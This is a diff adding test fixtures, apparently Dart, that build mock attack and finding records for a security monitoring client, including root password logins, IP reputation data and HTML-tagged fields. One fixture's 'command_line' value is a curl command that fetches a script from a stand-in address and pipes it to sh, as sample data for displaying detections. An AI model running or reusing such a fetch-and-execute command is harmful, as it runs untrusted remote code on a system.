@@ -403,3 +403,86 @@ Map<String, Object?> sensorEvent(
   'container': false,
   'count': 3,
 };
+
+const attackId = 'a77ac000-0000-4000-8000-000000000001';
+
+/// An attack of two findings on two hosts, in this status.
+Map<String, Object?> attack({String status = 'open', bool full = false}) => {
+  'id': attackId,
+  'status': status,
+  'severity': 'critical',
+  'base_severity': 'high',
+  'raised_by': ['hosts', 'phases'],
+  'title': '<b>Password login</b>',
+  'host_ids': ['h1', 'h2'],
+  'hosts': ['web-1', 'db-1'],
+  'phases': ['access', 'network'],
+  'finding_count': 2,
+  'open_finding_count': status == 'resolved' ? 0 : 2,
+  'first_seen_at': _t,
+  'last_seen_at': _t,
+  if (full) ...{
+    'findings': [
+      finding('f1', status: status),
+      finding('f2', status: status, title: 'Connection'),
+    ],
+    'timeline': [
+      {
+        'at': _t,
+        'finding_id': 'f1',
+        'severity': 'high',
+        'subject': {'type': 'host', 'id': 'h1', 'name': 'web-1'},
+        'title': 'Password login as root',
+        'text': '<i>Accepted password</i>',
+        'phase': 'access',
+      },
+    ],
+  },
+};
+
+/// What a newer server adds to a finding.
+Map<String, Object?> known() => {
+  'attack_id': attackId,
+  'context': {
+    'remote_address': '203.0.113.7',
+    'command_line': 'curl http://203.0.113.7/x | sh',
+    'zz_new': '<u>new</u>',
+  },
+  'addresses': [
+    {
+      'address': '203.0.113.7',
+      'public': true,
+      'hostname': '<i>host</i>.example.net',
+      'asn': 64500,
+      'network': '203.0.113.0/24',
+      'network_name': 'EXAMPLE',
+      'country': 'NL',
+      'lists': [
+        {'list': 'spamhaus-drop', 'kind': 'hijacked'},
+      ],
+      'host': null,
+      'scanner': false,
+      'report': {
+        'score': 87,
+        'reports': 12,
+        'last_reported_at': null,
+        'usage_type': '',
+      },
+      'checked_at': _t,
+    },
+    {
+      'address': '10.0.0.7',
+      'public': false,
+      'hostname': '',
+      'asn': 0,
+      'network': '',
+      'network_name': '',
+      'country': '',
+      'lists': <Object>[],
+      'host': {'type': 'host', 'id': 'h2', 'name': 'db-1'},
+      'scanner': true,
+      'report': null,
+      'checked_at': null,
+    },
+  ],
+};
